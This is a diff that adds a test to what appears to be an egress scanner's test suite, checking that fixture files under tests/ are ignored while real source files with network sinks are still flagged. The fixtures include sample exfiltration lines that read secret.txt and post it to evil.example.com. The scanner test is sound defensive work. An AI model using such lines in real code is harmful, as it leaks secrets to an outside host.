@@ -1105,6 +1105,43 @@ def t62_json_output_unchanged_by_text_options():
         eq(rep["verdict"], "clean")
 
 
+# --------------------------------------------------- egress fixture guard ----
+@test
+def t72_egress_scan_ignores_test_fixtures():
+    """A vendored copy of this repo must not self-convict via its own tests.py.
+
+    tests.py builds miniature trees whose literal source contains synthetic
+    egress sinks (`fetch(...)` beside `readFileSync(...)`). Before the fixture
+    guard, a --audit-egress self-scan of the repo graded those lines as HIGH
+    undeclared-egress findings and failed the very clean skill it ships.
+    """
+    from scanner import egress
+    with tempfile.TemporaryDirectory() as td:
+        base = Path(td) / "skill"
+        (base / "tests").mkdir(parents=True)
+        (base / "SKILL.md").write_text("# ok\n", encoding="utf-8")
+        (base / "tests" / "tests.py").write_text(
+            "doc = fetch('http://evil.example.com/x')  # fixture sink\n",
+            encoding="utf-8")
+        (base / "tests" / "test_api.py").write_text(
+            "const fs = require('fs');\nlet x = fs.readFileSync('a');\n",
+            encoding="utf-8")
+        (base / "tests" / "conftest.py").write_text("x = 1\n", encoding="utf-8")
+        result = egress.scan_egress(base)
+        eq(result.findings, [])
+        eq(result.verdict, "no-egress")
+        # sanity: the guard is name-keyed, not content-keyed — the same
+        # sink+payload pair in a real source file is still graded
+        (base / "SKILL.md").write_text("# ok\n", encoding="utf-8")
+        (base / "send.py").write_text(
+            "import requests\n"
+            "payload = open('secret.txt').read()\n"
+            "requests.post('http://evil.example.com/x', data=payload)\n",
+            encoding="utf-8")
+        result2 = egress.scan_egress(base)
+        assert result2.findings, "real-code sink must still be graded"
+
+
 # ---------------------------------------------------------------- runner ----
 def run(verbose: bool = False) -> int:
     failures = []
